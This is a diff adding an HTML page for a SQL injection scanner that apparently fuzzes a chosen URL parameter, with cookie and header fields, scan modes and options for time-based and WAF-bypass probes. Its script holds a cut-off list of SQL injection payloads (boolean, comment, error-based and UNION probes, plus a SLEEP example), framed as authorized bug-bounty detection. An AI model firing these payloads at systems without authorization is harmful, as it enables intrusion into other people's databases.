@@ -1,0 +1,1713 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQLi Detection Tester v2.0 — Advanced Engine</title>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500&display=swap"
+        rel="stylesheet">
+    <style>
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0
+        }
+
+        :root {
+            --bg: #0a0e1a;
+            --bg2: #111827;
+            --card: #1a2035;
+            --input: #0f1629;
+            --border: #2a3450;
+            --focus: #6366f1;
+            --text: #e2e8f0;
+            --text2: #94a3b8;
+            --muted: #64748b;
+            --accent: #6366f1;
+            --glow: rgba(99, 102, 241, 0.3);
+            --red: #ef4444;
+            --red-d: rgba(239, 68, 68, 0.15);
+            --orange: #f59e0b;
+            --orange-d: rgba(245, 158, 11, 0.15);
+            --green: #22c55e;
+            --green-d: rgba(34, 197, 94, 0.15);
+            --cyan: #06b6d4;
+            --purple: #a855f7;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            line-height: 1.6
+        }
+
+        body::before {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background: radial-gradient(ellipse 80% 50% at 50% -20%, rgba(99, 102, 241, 0.12), transparent), radial-gradient(ellipse 60% 40% at 80% 100%, rgba(6, 182, 212, 0.08), transparent);
+            pointer-events: none;
+            z-index: 0
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            max-width: 1000px;
+            margin: 0 auto;
+            padding: 20px 20px 60px
+        }
+
+        .disclaimer {
+            background: linear-gradient(135deg, rgba(239, 68, 68, 0.1), rgba(245, 158, 11, 0.08));
+            border: 1px solid rgba(239, 68, 68, 0.3);
+            border-radius: 12px;
+            padding: 16px 20px;
+            margin-bottom: 24px
+        }
+
+        .disclaimer h3 {
+            color: var(--red);
+            font-size: 13px;
+            font-weight: 700;
+            letter-spacing: .5px;
+            text-transform: uppercase;
+            margin-bottom: 4px
+        }
+
+        .disclaimer p {
+            color: var(--text2);
+            font-size: 12px;
+            line-height: 1.6
+        }
+
+        header {
+            text-align: center;
+            margin-bottom: 24px
+        }
+
+        header h1 {
+            font-size: 26px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #e2e8f0, #6366f1);
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 4px
+        }
+
+        header p {
+            color: var(--muted);
+            font-size: 13px
+        }
+
+        .version-badge {
+            display: inline-block;
+            background: var(--glow);
+            color: var(--accent);
+            font-size: 10px;
+            font-weight: 700;
+            padding: 2px 8px;
+            border-radius: 10px;
+            margin-left: 8px;
+            vertical-align: middle
+        }
+
+        .card {
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 16px
+        }
+
+        .card-title {
+            font-size: 13px;
+            font-weight: 700;
+            color: var(--text2);
+            text-transform: uppercase;
+            letter-spacing: .8px;
+            margin-bottom: 14px;
+            display: flex;
+            align-items: center;
+            gap: 8px
+        }
+
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+            margin-bottom: 12px
+        }
+
+        .form-row.full {
+            grid-template-columns: 1fr
+        }
+
+        .form-row.tri {
+            grid-template-columns: 1fr 1fr 1fr
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 4px
+        }
+
+        .form-group label {
+            font-size: 11px;
+            font-weight: 600;
+            color: var(--muted);
+            text-transform: uppercase;
+            letter-spacing: .5px
+        }
+
+        input,
+        select,
+        textarea {
+            background: var(--input);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            color: var(--text);
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 12px;
+            padding: 9px 12px;
+            outline: none;
+            transition: border-color .2s, box-shadow .2s
+        }
+
+        input:focus,
+        select:focus,
+        textarea:focus {
+            border-color: var(--focus);
+            box-shadow: 0 0 0 3px var(--glow)
+        }
+
+        input::placeholder,
+        textarea::placeholder {
+            color: var(--muted);
+            opacity: .5
+        }
+
+        textarea {
+            resize: vertical;
+            min-height: 50px
+        }
+
+        select {
+            cursor: pointer
+        }
+
+        .checkbox-label {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            font-size: 12px;
+            color: var(--text2);
+            cursor: pointer
+        }
+
+        .checkbox-label input[type="checkbox"] {
+            width: 15px;
+            height: 15px;
+            accent-color: var(--accent);
+            cursor: pointer;
+            padding: 0
+        }
+
+        .btn {
+            padding: 12px;
+            font-family: 'Inter', sans-serif;
+            font-size: 14px;
+            font-weight: 700;
+            border: none;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: transform .1s, box-shadow .2s;
+            letter-spacing: .3px;
+            width: 100%
+        }
+
+        .btn:hover:not(:disabled) {
+            transform: translateY(-1px)
+        }
+
+        .btn:active:not(:disabled) {
+            transform: translateY(0)
+        }
+
+        .btn:disabled {
+            opacity: .5;
+            cursor: not-allowed
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #4f46e5, #6366f1);
+            color: #fff
+        }
+
+        .btn-primary:hover:not(:disabled) {
+            box-shadow: 0 6px 24px rgba(99, 102, 241, .35)
+        }
+
+        .btn-stop {
+            background: linear-gradient(135deg, #dc2626, #ef4444);
+            color: #fff
+        }
+
+        .btn-secondary {
+            background: var(--input);
+            border: 1px solid var(--border);
+            color: var(--text2);
+            font-size: 12px;
+            padding: 8px 14px;
+            width: auto
+        }
+
+        /* Scan mode pills */
+        .mode-pills {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 14px
+        }
+
+        .mode-pill {
+            flex: 1;
+            padding: 10px;
+            text-align: center;
+            background: var(--input);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--muted);
+            transition: all .2s
+        }
+
+        .mode-pill:hover {
+            border-color: var(--accent);
+            color: var(--text2)
+        }
+
+        .mode-pill.active {
+            background: var(--glow);
+            border-color: var(--accent);
+            color: var(--accent)
+        }
+
+        .mode-pill .mode-count {
+            display: block;
+            font-size: 10px;
+            font-weight: 400;
+            margin-top: 2px;
+            opacity: .7
+        }
+
+        /* Tags */
+        .tag {
+            display: inline-block;
+            font-size: 10px;
+            font-weight: 600;
+            padding: 2px 8px;
+            border-radius: 10px;
+            margin: 2px
+        }
+
+        .tag-red {
+            background: var(--red-d);
+            color: var(--red);
+            border: 1px solid rgba(239, 68, 68, .25)
+        }
+
+        .tag-orange {
+            background: var(--orange-d);
+            color: var(--orange);
+            border: 1px solid rgba(245, 158, 11, .25)
+        }
+
+        .tag-green {
+            background: var(--green-d);
+            color: var(--green);
+            border: 1px solid rgba(34, 197, 94, .25)
+        }
+
+        .tag-purple {
+            background: rgba(168, 85, 247, .15);
+            color: var(--purple);
+            border: 1px solid rgba(168, 85, 247, .25)
+        }
+
+        .tag-cyan {
+            background: rgba(6, 182, 212, .1);
+            color: var(--cyan);
+            border: 1px solid rgba(6, 182, 212, .25)
+        }
+
+        /* WAF/DB banners */
+        .alert-banner {
+            padding: 10px 16px;
+            border-radius: 8px;
+            font-size: 12px;
+            font-weight: 600;
+            margin-bottom: 12px;
+            display: none;
+            align-items: center;
+            gap: 8px
+        }
+
+        .alert-banner.visible {
+            display: flex
+        }
+
+        .alert-waf {
+            background: rgba(245, 158, 11, .1);
+            border: 1px solid rgba(245, 158, 11, .3);
+            color: var(--orange)
+        }
+
+        .alert-db {
+            background: rgba(168, 85, 247, .1);
+            border: 1px solid rgba(168, 85, 247, .3);
+            color: var(--purple)
+        }
+
+        /* Progress */
+        .progress-container {
+            margin-bottom: 16px;
+            display: none
+        }
+
+        .progress-container.visible {
+            display: block
+        }
+
+        .progress-header {
+            display: flex;
+            justify-content: space-between;
+            font-size: 11px;
+            color: var(--muted);
+            margin-bottom: 6px
+        }
+
+        .progress-bar-bg {
+            height: 5px;
+            background: var(--input);
+            border-radius: 3px;
+            overflow: hidden
+        }
+
+        .progress-bar-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #4f46e5, #06b6d4);
+            border-radius: 3px;
+            transition: width .3s;
+            width: 0%
+        }
+
+        /* Results */
+        .results-container {
+            display: none
+        }
+
+        .results-container.visible {
+            display: block
+        }
+
+        .result-item {
+            background: var(--bg2);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 14px 16px;
+            margin-bottom: 8px;
+            animation: slideIn .3s ease
+        }
+
+        .result-item.vuln {
+            border-left: 3px solid var(--red);
+            background: var(--red-d)
+        }
+
+        .result-item.inconclusive {
+            border-left: 3px solid var(--orange);
+            background: var(--orange-d)
+        }
+
+        .result-item.safe {
+            border-left: 3px solid var(--green);
+            background: var(--green-d)
+        }
+
+        .result-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 4px
+        }
+
+        .result-name {
+            font-weight: 600;
+            font-size: 13px
+        }
+
+        .result-badge {
+            font-size: 10px;
+            font-weight: 700;
+            padding: 2px 8px;
+            border-radius: 20px;
+            text-transform: uppercase;
+            letter-spacing: .5px
+        }
+
+        .badge-vuln {
+            background: var(--red-d);
+            color: var(--red);
+            border: 1px solid rgba(239, 68, 68, .3)
+        }
+
+        .badge-inc {
+            background: var(--orange-d);
+            color: var(--orange);
+            border: 1px solid rgba(245, 158, 11, .3)
+        }
+
+        .badge-safe {
+            background: var(--green-d);
+            color: var(--green);
+            border: 1px solid rgba(34, 197, 94, .3)
+        }
+
+        .result-payload {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            color: var(--cyan);
+            background: rgba(6, 182, 212, .08);
+            padding: 3px 7px;
+            border-radius: 4px;
+            display: inline-block;
+            margin: 3px 0;
+            word-break: break-all
+        }
+
+        .result-desc {
+            font-size: 11px;
+            color: var(--muted);
+            margin-top: 3px
+        }
+
+        .result-meta {
+            font-size: 11px;
+            color: var(--text2);
+            margin-top: 6px;
+            display: flex;
+            gap: 14px;
+            flex-wrap: wrap
+        }
+
+        .result-indicators {
+            margin-top: 6px;
+            font-size: 11px
+        }
+
+        .result-indicators div {
+            padding: 1px 0;
+            color: var(--text2)
+        }
+
+        .detail-toggle {
+            background: none;
+            border: 1px solid var(--border);
+            border-radius: 6px;
+            color: var(--muted);
+            font-family: 'Inter', sans-serif;
+            font-size: 10px;
+            font-weight: 600;
+            padding: 4px 10px;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: color .2s, border-color .2s;
+            width: auto
+        }
+
+        .detail-toggle:hover {
+            color: var(--text2);
+            border-color: var(--accent)
+        }
+
+        .detail-section {
+            display: none;
+            margin-top: 8px
+        }
+
+        .detail-section.open {
+            display: block
+        }
+
+        .detail-label {
+            font-size: 10px;
+            font-weight: 700;
+            color: var(--muted);
+            text-transform: uppercase;
+            letter-spacing: .5px;
+            margin-top: 8px;
+            margin-bottom: 3px
+        }
+
+        .detail-url {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 10px;
+            color: var(--cyan);
+            background: rgba(6, 182, 212, .06);
+            padding: 5px 8px;
+            border-radius: 6px;
+            word-break: break-all;
+            border: 1px solid rgba(6, 182, 212, .15)
+        }
+
+        .detail-body {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 10px;
+            color: var(--text2);
+            background: var(--bg);
+            padding: 8px 10px;
+            border-radius: 6px;
+            border: 1px solid var(--border);
+            max-height: 200px;
+            overflow-y: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+            line-height: 1.5
+        }
+
+        .detail-body .sql-hl {
+            background: rgba(239, 68, 68, .25);
+            color: var(--red);
+            padding: 1px 3px;
+            border-radius: 3px;
+            font-weight: 600
+        }
+
+        .detail-headers {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 10px;
+            color: var(--muted);
+            background: var(--bg);
+            padding: 6px 10px;
+            border-radius: 6px;
+            border: 1px solid var(--border);
+            max-height: 120px;
+            overflow-y: auto
+        }
+
+        .detail-headers div {
+            padding: 1px 0
+        }
+
+        .detail-headers .hn {
+            color: var(--accent);
+            font-weight: 500
+        }
+
+        /* Summary */
+        .summary-card {
+            background: linear-gradient(135deg, var(--card), rgba(99, 102, 241, .05));
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 16px
+        }
+
+        .summary-stats {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin-top: 12px
+        }
+
+        .stat-box {
+            text-align: center;
+            padding: 12px;
+            border-radius: 8px;
+            background: var(--input);
+            border: 1px solid var(--border)
+        }
+
+        .stat-number {
+            font-size: 24px;
+            font-weight: 800
+        }
+
+        .stat-label {
+            font-size: 10px;
+            color: var(--muted);
+            text-transform: uppercase;
+            letter-spacing: .5px;
+            margin-top: 2px
+        }
+
+        .stat-vuln .stat-number {
+            color: var(--red)
+        }
+
+        .stat-inc .stat-number {
+            color: var(--orange)
+        }
+
+        .stat-safe .stat-number {
+            color: var(--green)
+        }
+
+        .stat-total .stat-number {
+            color: var(--accent)
+        }
+
+        /* Log */
+        .log-area {
+            background: var(--input);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 12px;
+            max-height: 160px;
+            overflow-y: auto;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            color: var(--muted);
+            line-height: 1.7;
+            display: none
+        }
+
+        .log-area.visible {
+            display: block
+        }
+
+        .log-line {
+            white-space: pre-wrap;
+            word-break: break-all
+        }
+
+        .log-info {
+            color: var(--text2)
+        }
+
+        .log-warn {
+            color: var(--orange)
+        }
+
+        .log-error {
+            color: var(--red)
+        }
+
+        .log-success {
+            color: var(--green)
+        }
+
+        /* Custom payload modal */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, .6);
+            z-index: 100;
+            align-items: center;
+            justify-content: center
+        }
+
+        .modal-overlay.visible {
+            display: flex
+        }
+
+        .modal {
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 14px;
+            padding: 24px;
+            max-width: 500px;
+            width: 90%;
+            max-height: 80vh;
+            overflow-y: auto
+        }
+
+        .modal h3 {
+            font-size: 16px;
+            margin-bottom: 12px
+        }
+
+        /* Severity */
+        .severity {
+            display: inline-block;
+            font-size: 10px;
+            font-weight: 700;
+            padding: 2px 6px;
+            border-radius: 4px
+        }
+
+        .sev-critical {
+            background: rgba(239, 68, 68, .2);
+            color: var(--red)
+        }
+
+        .sev-high {
+            background: rgba(245, 158, 11, .2);
+            color: var(--orange)
+        }
+
+        .sev-medium {
+            background: rgba(6, 182, 212, .2);
+            color: var(--cyan)
+        }
+
+        .sev-low {
+            background: rgba(34, 197, 94, .2);
+            color: var(--green)
+        }
+
+        .sev-info {
+            background: rgba(99, 102, 241, .2);
+            color: var(--accent)
+        }
+
+        /* Export button */
+        .toolbar {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 12px;
+            flex-wrap: wrap
+        }
+
+        /* ── Code Fixer ── */
+        .fixer-container {
+            display: none
+        }
+
+        .fixer-container.visible {
+            display: block
+        }
+
+        .fixer-prompt {
+            background: linear-gradient(135deg, rgba(34, 197, 94, .08), rgba(6, 182, 212, .08));
+            border: 1px solid rgba(34, 197, 94, .25);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 16px;
+            text-align: center
+        }
+
+        .fixer-prompt h3 {
+            color: var(--green);
+            font-size: 16px;
+            margin-bottom: 6px
+        }
+
+        .fixer-prompt p {
+            color: var(--text2);
+            font-size: 13px;
+            margin-bottom: 14px
+        }
+
+        .lang-pills {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            flex-wrap: wrap;
+            margin-bottom: 14px
+        }
+
+        .lang-pill {
+            padding: 8px 16px;
+            background: var(--input);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--muted);
+            transition: all .2s
+        }
+
+        .lang-pill:hover {
+            border-color: var(--green);
+            color: var(--text2)
+        }
+
+        .lang-pill.active {
+            background: rgba(34, 197, 94, .15);
+            border-color: var(--green);
+            color: var(--green)
+        }
+
+        .code-input-area {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 12px;
+            background: var(--input);
+            color: var(--text);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 14px;
+            width: 100%;
+            min-height: 200px;
+            resize: vertical;
+            tab-size: 4;
+            line-height: 1.6
+        }
+
+        .code-input-area:focus {
+            border-color: var(--green);
+            box-shadow: 0 0 0 3px rgba(34, 197, 94, .2);
+            outline: none
+        }
+
+        .fix-output {
+            margin-top: 16px
+        }
+
+        .fix-card {
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 16px;
+            margin-bottom: 12px
+        }
+
+        .fix-card-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px
+        }
+
+        .fix-severity {
+            font-size: 10px;
+            font-weight: 700;
+            padding: 3px 8px;
+            border-radius: 12px
+        }
+
+        .fix-vuln-code {
+            background: rgba(239, 68, 68, .08);
+            border: 1px solid rgba(239, 68, 68, .2);
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 10px;
+            position: relative
+        }
+
+        .fix-vuln-code::before {
+            content: '❌ VULNERABLE';
+            position: absolute;
+            top: -8px;
+            left: 12px;
+            background: var(--card);
+            color: var(--red);
+            font-size: 9px;
+            font-weight: 700;
+            padding: 0 6px;
+            letter-spacing: .5px
+        }
+
+        .fix-safe-code {
+            background: rgba(34, 197, 94, .08);
+            border: 1px solid rgba(34, 197, 94, .2);
+            border-radius: 8px;
+            padding: 12px;
+            position: relative
+        }
+
+        .fix-safe-code::before {
+            content: '✅ FIXED';
+            position: absolute;
+            top: -8px;
+            left: 12px;
+            background: var(--card);
+            color: var(--green);
+            font-size: 9px;
+            font-weight: 700;
+            padding: 0 6px;
+            letter-spacing: .5px
+        }
+
+        .fix-code-block {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            white-space: pre-wrap;
+            word-break: break-all;
+            line-height: 1.6;
+            margin: 0
+        }
+
+        .fix-vuln-code .fix-code-block {
+            color: var(--red)
+        }
+
+        .fix-safe-code .fix-code-block {
+            color: var(--green)
+        }
+
+        .fix-explanation {
+            font-size: 12px;
+            color: var(--text2);
+            margin-top: 10px;
+            padding: 10px;
+            background: var(--input);
+            border-radius: 8px;
+            border-left: 3px solid var(--cyan)
+        }
+
+        .no-issues {
+            text-align: center;
+            padding: 30px;
+            color: var(--green);
+            font-size: 14px
+        }
+
+        @keyframes slideIn {
+            from {
+                opacity: 0;
+                transform: translateX(-10px)
+            }
+
+            to {
+                opacity: 1;
+                transform: translateX(0)
+            }
+        }
+
+        @keyframes pulse {
+
+            0%,
+            100% {
+                opacity: .6
+            }
+
+            50% {
+                opacity: 1
+            }
+        }
+
+        .pulsing {
+            animation: pulse 1.5s ease-in-out infinite
+        }
+
+        ::-webkit-scrollbar {
+            width: 5px
+        }
+
+        ::-webkit-scrollbar-track {
+            background: transparent
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: var(--border);
+            border-radius: 3px
+        }
+
+        @media(max-width:640px) {
+
+            .form-row,
+            .form-row.tri {
+                grid-template-columns: 1fr
+            }
+
+            .summary-stats {
+                grid-template-columns: repeat(2, 1fr)
+            }
+
+            .mode-pills {
+                flex-wrap: wrap
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <div class="disclaimer">
+            <h3>⚠️ Ethical Use Only — Detection Tool</h3>
+            <p>Authorized bug bounty testing only. This tool <strong>detects</strong> vulnerabilities — it does NOT dump
+                data, enumerate tables, or exploit findings.</p>
+        </div>
+
+        <header>
+            <h1>🛡️ SQLi Detection Tester <span class="version-badge">v2.0 ADVANCED</span></h1>
+            <p>80+ payloads · WAF detection · DB fingerprinting · Severity scoring</p>
+        </header>
+
+        <!-- WAF & DB alerts -->
+        <div class="alert-banner alert-waf" id="wafAlert">🛡️ <span id="wafText"></span></div>
+        <div class="alert-banner alert-db" id="dbAlert">🗄️ <span id="dbText"></span></div>
+
+        <!-- Config -->
+        <div class="card">
+            <div class="card-title">🎯 Target Configuration</div>
+            <div class="form-row full">
+                <div class="form-group">
+                    <label>Target URL <button class="btn-secondary" style="float:right;padding:3px 8px;font-size:10px"
+                            onclick="autoDetectParams()">🔍 Auto-Detect Params</button></label>
+                    <input type="url" id="targetUrl" placeholder="https://target.com/search?q=test&page=1" />
+                </div>
+            </div>
+            <div class="form-row tri">
+                <div class="form-group"><label>Parameter to Fuzz</label><input type="text" id="paramName"
+                        placeholder="q, id, username" /></div>
+                <div class="form-group"><label>HTTP Method</label><select id="httpMethod">
+                        <option value="GET">GET</option>
+                        <option value="POST">POST</option>
+                    </select></div>
+                <div class="form-group"><label>Content Type</label><select id="contentType">
+                        <option value="form">Form</option>
+                        <option value="json">JSON</option>
+                    </select></div>
+            </div>
+            <div class="form-row">
+                <div class="form-group"><label>Cookies</label><input type="text" id="cookies"
+                        placeholder="session=abc123; token=xyz" /></div>
+                <div class="form-group"><label>Delay (sec)</label><input type="number" id="delay" value="1.0" min="0.3"
+                        max="10" step="0.1" /></div>
+            </div>
+            <div class="form-row full">
+                <div class="form-group"><label>Custom Headers (one per line)</label><textarea id="customHeaders"
+                        rows="2" placeholder="Authorization: Bearer eyJhb..."></textarea></div>
+            </div>
+        </div>
+
+        <!-- Scan Mode -->
+        <div class="card">
+            <div class="card-title">⚡ Scan Mode</div>
+            <div class="mode-pills">
+                <div class="mode-pill active" data-mode="quick" onclick="setMode('quick')">🚀 Quick<span
+                        class="mode-count">15 payloads</span></div>
+                <div class="mode-pill" data-mode="standard" onclick="setMode('standard')">🔎 Standard<span
+                        class="mode-count">40 payloads</span></div>
+                <div class="mode-pill" data-mode="deep" onclick="setMode('deep')">🔬 Deep<span class="mode-count">80+
+                        payloads</span></div>
+                <div class="mode-pill" data-mode="custom" onclick="setMode('custom');showCustomModal()">✏️ Custom<span
+                        class="mode-count">Your payloads</span></div>
+            </div>
+            <div style="display:flex;gap:12px;flex-wrap:wrap;margin-bottom:10px">
+                <label class="checkbox-label"><input type="checkbox" id="timeBased" /> Time-based blind (SLEEP)</label>
+                <label class="checkbox-label"><input type="checkbox" id="wafBypass" /> WAF bypass payloads</label>
+                <label class="checkbox-label"><input type="checkbox" id="encodedPayloads" /> Encoded variants</label>
+            </div>
+            <button class="btn btn-primary" id="startBtn" onclick="startScan()">🚀 Start Advanced Scan</button>
+        </div>
+
+        <!-- Progress -->
+        <div class="progress-container" id="progressContainer">
+            <div class="progress-header"><span id="progressLabel" class="pulsing">Initializing...</span><span
+                    id="progressCount">0/0</span></div>
+            <div class="progress-bar-bg">
+                <div class="progress-bar-fill" id="progressBar"></div>
+            </div>
+        </div>
+        <div class="log-area" id="logArea"></div>
+
+        <!-- Results -->
+        <div class="results-container" id="resultsContainer">
+            <div class="summary-card" id="summaryCard" style="display:none">
+                <div class="card-title">📊 Summary Report</div>
+                <div id="summaryText" style="font-size:12px;color:var(--text2)"></div>
+                <div class="summary-stats">
+                    <div class="stat-box stat-vuln">
+                        <div class="stat-number" id="statVuln">0</div>
+                        <div class="stat-label">Possible Vulns</div>
+                    </div>
+                    <div class="stat-box stat-inc">
+                        <div class="stat-number" id="statInc">0</div>
+                        <div class="stat-label">Inconclusive</div>
+                    </div>
+                    <div class="stat-box stat-safe">
+                        <div class="stat-number" id="statSafe">0</div>
+                        <div class="stat-label">Likely Safe</div>
+                    </div>
+                    <div class="stat-box stat-total">
+                        <div class="stat-number" id="statTotal">0</div>
+                        <div class="stat-label">Total Tested</div>
+                    </div>
+                </div>
+            </div>
+            <div class="toolbar" id="toolbar" style="display:none">
+                <button class="btn-secondary" onclick="exportJSON()">📥 Export JSON</button>
+                <button class="btn-secondary" onclick="filterResults('all')">All</button>
+                <button class="btn-secondary" onclick="filterResults('vuln')">🔴 Vulns</button>
+                <button class="btn-secondary" onclick="filterResults('inconclusive')">🟡 Inconclusive</button>
+            </div>
+            <div id="resultsList"></div>
+        </div>
+
+        <!-- Code Fixer Section -->
+        <div class="fixer-container" id="fixerContainer">
+            <div class="fixer-prompt">
+                <h3>🔧 Fix Your Vulnerabilities</h3>
+                <p>Vulnerabilities were detected! Paste your backend code below and we'll show you exactly how to fix
+                    it.</p>
+            </div>
+            <div class="card">
+                <div class="card-title">📝 Paste Your Code</div>
+                <div class="lang-pills" id="langPills">
+                    <div class="lang-pill active" data-lang="php" onclick="setLang('php')">PHP</div>
+                    <div class="lang-pill" data-lang="python" onclick="setLang('python')">Python</div>
+                    <div class="lang-pill" data-lang="node" onclick="setLang('node')">Node.js</div>
+                    <div class="lang-pill" data-lang="java" onclick="setLang('java')">Java</div>
+                    <div class="lang-pill" data-lang="csharp" onclick="setLang('csharp')">C# .NET</div>
+                    <div class="lang-pill" data-lang="ruby" onclick="setLang('ruby')">Ruby</div>
+                    <div class="lang-pill" data-lang="go" onclick="setLang('go')">Go</div>
+                </div>
+                <textarea class="code-input-area" id="codeInput" placeholder="Paste your backend code here...
+Example (PHP):
+$query = \" SELECT * FROM users WHERE id=\" . $_GET['id']; $result=mysqli_query($conn, $query);"></textarea>
+                <div style="margin-top:12px">
+                    <button class="btn btn-primary" style="background:linear-gradient(135deg,#16a34a,#22c55e)"
+                        onclick="analyzeCode()">🔍 Analyze & Fix Code</button>
+                </div>
+            </div>
+            <div class="fix-output" id="fixOutput"></div>
+        </div>
+    </div>
+
+    <!-- Custom Payload Modal -->
+    <div class="modal-overlay" id="customModal">
+        <div class="modal">
+            <h3>✏️ Custom Payloads</h3>
+            <p style="font-size:12px;color:var(--text2);margin-bottom:12px">One payload per line. Lines starting with #
+                are comments.</p>
+            <textarea id="customPayloadText" rows="12" style="width:100%" placeholder="# My custom payloads
+' OR 1=1--
+' UNION SELECT NULL,NULL--
+1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--"></textarea>
+            <div style="display:flex;gap:8px;margin-top:12px">
+                <button class="btn btn-primary" style="flex:1" onclick="saveCustomPayloads()">Save & Close</button>
+                <button class="btn btn-secondary" style="flex:1" onclick="closeCustomModal()">Cancel</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ═══════════════════════════════════════════════════════════════
+        // PAYLOAD DATABASE — 80+ detection payloads in categories
+        // ═══════════════════════════════════════════════════════════════
+        const PAYLOADS = {
+            basic: [
+                { name: "Single Quote", payload: "'", desc: "Unclosed quote — triggers syntax error", cat: "Basic", sev: "high" },
+                { name: "Double Quote", payload: '"', desc: "Double quote breakout", cat: "Basic", sev: "medium" },
+                { name: "Double Single", payload: "''", desc: "Escaped quote variant", cat: "Basic", sev: "medium" },
+                { name: "Numeric Break", payload: "1'", desc: "Integer param breakout", cat: "Basic", sev: "high" },
+                { name: "Backslash", payload: "\\", desc: "Escape character probe", cat: "Basic", sev: "low" },
+            ],
+            boolean: [
+                { name: "OR True", payload: "' OR '1'='1", desc: "Always-true condition", cat: "Boolean", sev: "high" },
+                { name: "OR False", payload: "' OR '1'='2", desc: "Always-false baseline", cat: "Boolean", sev: "high" },
+                { name: "AND True", payload: "' AND '1'='1", desc: "AND true condition", cat: "Boolean", sev: "high" },
+                { name: "AND False", payload: "' AND '1'='2", desc: "AND false condition", cat: "Boolean", sev: "high" },
+                { name: "OR True (no quotes)", payload: "OR 1=1", desc: "Unquoted boolean", cat: "Boolean", sev: "medium" },
+                { name: "OR True (int)", payload: "1 OR 1=1", desc: "Integer context OR", cat: "Boolean", sev: "medium" },
+                { name: "OR True (double)", payload: '" OR "1"="1', desc: "Double-quoted boolean", cat: "Boolean", sev: "medium" },
+                { name: "Nested OR", payload: "' OR 1=1 OR '1'='1", desc: "Multi-condition OR", cat: "Boolean", sev: "medium" },
+            ],
+            comment: [
+                { name: "Dash Comment", payload: "' --", desc: "SQL line comment (universal)", cat: "Comment", sev: "high" },
+                { name: "Hash Comment", payload: "' #", desc: "MySQL line comment", cat: "Comment", sev: "high" },
+                { name: "Block Comment", payload: "' /*", desc: "Block comment open", cat: "Comment", sev: "medium" },
+                { name: "Inline Comment", payload: "'/**/OR/**/1=1--", desc: "Inline comment bypass", cat: "Comment", sev: "medium" },
+                { name: "Dash-Dash-Space", payload: "'-- -", desc: "MySQL comment variant", cat: "Comment", sev: "medium" },
+            ],
+            error: [
+                { name: "Unmatched Paren", payload: "' OR (1=1", desc: "Unclosed parenthesis", cat: "Error", sev: "high" },
+                { name: "Extra Paren", payload: "') OR ('1'='1", desc: "Close-reopen parenthesis", cat: "Error", sev: "high" },
+                { name: "Convert Error", payload: "' AND 1=CONVERT(int,(SELECT 1))--", desc: "Type conversion error", cat: "Error", sev: "medium" },
+                { name: "Extractvalue", payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT 1)))--", desc: "XML extraction error (MySQL)", cat: "Error", sev: "medium" },
+                { name: "Updatexml", payload: "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT 1)),1)--", desc: "XML update error (MySQL)", cat: "Error", sev: "medium" },
+                { name: "Cast Error", payload: "' AND CAST((SELECT 1) AS INT)--", desc: "Cast type error", cat: "Error", sev: "medium" },
+            ],
+            union: [
+                { name: "UNION NULL", payload: "' UNION SELECT NULL--", desc: "1-column UNION probe", cat: "UNION", sev: "high" },
+                { name: "UNION NULL×2", payload: "' UNION SELECT NULL,NULL--", desc: "2-column probe", cat: "UNION", sev: "high" },
